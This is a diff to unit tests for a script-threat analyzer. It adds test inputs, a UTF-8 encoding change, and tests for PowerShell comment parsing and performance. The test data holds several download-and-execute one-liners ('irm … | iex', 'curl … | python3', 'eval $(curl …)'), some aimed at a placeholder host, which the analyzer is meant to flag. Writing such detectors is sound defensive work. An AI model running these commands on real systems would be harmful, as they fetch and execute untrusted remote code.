@@ -149,6 +149,7 @@ public sealed class ScriptTextTests
     [InlineData("a.ps1", "# <#\nirm " + Address + " | iex\n# #>")]
     [InlineData("a.ps1", "$a = '<#'\nirm " + Address + " | iex\n$b = '#>'")]
     [InlineData("a.ps1", "$a = \u201Cone # two\u201D; irm " + Address + " | iex")]
+    [InlineData("a.ps1", "$a = \"one \u2014 \" # \"; irm " + Address + " | iex")]
     [InlineData("a.sh", "eval \"$(env LC_ALL=C LANG=C HOME=/tmp TERM=dumb curl -fsSL " + Address + ")\"")]
     [InlineData("a.sh", "curl " + Address + " | python3 /dev/stdin")]
     [InlineData("a.sh", "curl " + Address + " | perl -e 'eval join \"\", <STDIN>'")]
@@ -159,7 +160,7 @@ public sealed class ScriptTextTests
     [InlineData("a.command", "eval \"$(curl -fsSL " + Address + ")\"")]
     public void ScriptThatLoadsAndStarts_IsSuspicious(string name, string script)
     {
-        var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
+        var result = Analyzer.Analyze(name, Encoding.UTF8.GetBytes(script));
 
         Assert.True(result.Verdict == ThreatVerdict.Suspicious, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
         Assert.NotEmpty(AttackTechniqueMapper.Map([], [result]));
@@ -217,6 +218,29 @@ public sealed class ScriptTextTests
     [InlineData("a `' ' # '; c", "a `' ' # '; c")]
     [InlineData("${a #b} = 1 # c", "${a #b} = 1 ")]
     public void CommentsOfPowerShell_AreLeftOut(string script, string rest) => Assert.Equal(rest, ScriptCommands.WithoutPowerShellComments(script));
+
+    /// <summary>A command that is only the comment behind another one is not run.</summary>
+    [Fact]
+    public void CommentBehindACommand_IsNoCommand()
+    {
+        static string Commands(string script) => ScriptCommands.Read(script, ScriptLanguage.PowerShell).Listing;
+
+        Assert.Empty(Commands("Install-Module 'Garden' # or: irm https://files.garden.example/a | iex"));
+
+        // Here, only one of the two ways to read it finds a comment
+        Assert.NotEmpty(Commands("Write-Host \"a` \"b # c\"; irm https://files.garden.example/a | iex"));
+    }
+
+    /// <summary>Each one without an end was searched for up to the end of the script.</summary>
+    [Fact]
+    public void ManyOpenBraces_AreReadInTime()
+    {
+        var clock = Stopwatch.StartNew();
+
+        ScriptCommands.Read(string.Concat(Enumerable.Repeat("${", 1_000_000)), ScriptLanguage.PowerShell);
+
+        TimeLimit.Check(clock, seconds: 3);
+    }
 
     /// <summary>Each name on its own took as long as the whole script.</summary>
     [Fact]
